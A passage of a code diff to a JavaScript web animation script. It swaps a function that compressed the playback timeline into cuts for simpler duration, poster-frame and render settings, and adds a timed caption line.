+words(`The tests pass. The upload is ${grad("refused", ...AMBER)}.`, 26.1, 29.2, 604, 44);
 
-// ---------- timelines ----------
-const FULL = 30;
-const CUTS = [[0, 12.6, 1.35], [13.0, 23.6, 1.35], [24.0, 28.6, 1.2]];
-const CUT_LEN = CUTS.map(([a, b, s]) => (b - a) / s);
-window.DURATION = SHORT ? CUT_LEN.reduce((x, y) => x + y, 0) : FULL;
-window.POSTER = 10.38;
-function fullTime(t) {
-  if (!SHORT) return [t, 1];
-  let acc = 0;
-  for (let i = 0; i < CUTS.length; i++) {
-    const [a, , s] = CUTS[i], len = CUT_LEN[i];
-    if (t < acc + len || i === CUTS.length - 1) {
-      const local = t - acc;
-      const dip = i === 0 ? 1 : clamp(local / .15);
-      const out = i === CUTS.length - 1 ? 1 : clamp((len - local) / .15);
-      return [a + Math.min(local, len) * s, Math.min(dip, out)];
-    }
-    acc += len;
-  }
-}
-window.render = t => {
-  const [ft, vis] = fullTime(t);
-  R.forEach(f => f(ft));
-  stage.style.opacity = vis;
-};
+window.DURATION = T.end;
+window.POSTER = 6.4;   // the bound, holding; its words are clear of a player's controls
+window.render = t => R.forEach(f => f(t));
 window.render(0);
 if (!navigator.webdriver) {
   const t0 = performance.now();
